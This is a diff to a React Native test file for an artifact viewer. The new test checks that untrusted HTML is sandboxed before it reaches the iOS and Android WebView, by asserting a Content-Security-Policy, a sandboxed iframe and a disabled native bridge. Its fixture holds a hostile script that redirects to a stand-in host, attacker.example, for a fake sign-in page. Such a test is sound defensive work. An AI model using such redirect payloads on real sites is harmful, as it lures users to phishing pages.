@@ -1,13 +1,31 @@
+import { Module } from 'node:module'
 import type { IssuePanelArtifact } from '@podium/model'
 import { act, cleanup, fireEvent, render, screen } from '@testing-library/react'
-import { afterEach, expect, it, vi } from 'vitest'
+import { Platform } from 'react-native'
+import { afterAll, afterEach, beforeAll, expect, it, vi } from 'vitest'
 import { ContentActivity, useContentVisible } from '../lib/visible-content'
 
 // The full-screen viewer (boards Artifact, ArtifactDrag): "2 of 3", one page
 // per artifact, an opaque ground, a close control.
 
+const originalOS = Platform.OS
+const webview = vi.fn<(props: { source: { uri: string }; useExpoModulesBridge?: boolean }) => null>(
+  () => null,
+)
+const nativeRequire = Module.prototype.require
+let requireMock: ReturnType<typeof vi.spyOn>
+beforeAll(() => {
+  // The viewer resolves the native module lazily with CommonJS require.
+  // Replace only that native boundary; Vitest's ESM mocks cannot intercept it.
+  requireMock = vi.spyOn(Module.prototype, 'require').mockImplementation(function (id: string) {
+    if (id === '@expo/dom-webview') return { WebView: webview }
+    return nativeRequire.call(this, id)
+  })
+})
+afterAll(() => requireMock.mockRestore())
 afterEach(() => {
   cleanup()
+  Platform.OS = originalOS
   vi.clearAllMocks()
 })
 
@@ -228,6 +246,40 @@ it('shows a PDF in the page instead of its bytes as text', () => {
   )
   expect(media.fetch).not.toHaveBeenCalled()
 })
+
+it.each(['ios', 'android'] as const)(
+  'contains hostile HTML before handing it to the %s WebView',
+  async (os) => {
+    Platform.OS = os
+    media.fetch.mockResolvedValueOnce(
+      new Response(`<!doctype html><html><head>
+        <script>location='https://attacker.example/podium-sign-in'</script>
+        </head><body><button onclick="this.textContent='clicked'">Preview</button></body></html>`),
+    )
+    render(
+      <ArtifactViewer
+        artifact={art('index.html')}
+        url="https://podium.example/files/artifact/issue/art/index.html"
+        onClose={() => {}}
+      />,
+    )
+    await screen.findByTestId('artifact-html-webview')
+    const props = webview.mock.lastCall?.[0]
+    expect(props).toBeDefined()
+    const uri = props?.source.uri ?? ''
+    expect(uri).toMatch(/^data:text\/html;charset=utf-8;base64,/)
+    const html = new TextDecoder().decode(
+      Uint8Array.from(atob(uri.slice(uri.indexOf(',') + 1)), (c) => c.charCodeAt(0)),
+    )
+    const doc = new DOMParser().parseFromString(html, 'text/html')
+    const meta = doc.head.firstElementChild
+    expect(meta?.getAttribute('http-equiv')).toBe('Content-Security-Policy')
+    expect(meta?.getAttribute('content')).toContain("connect-src 'none'")
+    expect(meta?.getAttribute('content')).toContain("form-action 'none'")
+    expect(doc.querySelector('iframe')?.getAttribute('sandbox')).toBe('allow-scripts')
+    expect(props?.useExpoModulesBridge).toBe(false)
+  },
+)
 
 it("reads only its own messages from an artifact page and never limits the page's zoom", () => {
   expect(readPageMessage('podium-zoom:1')).toEqual({ zoomed: true })
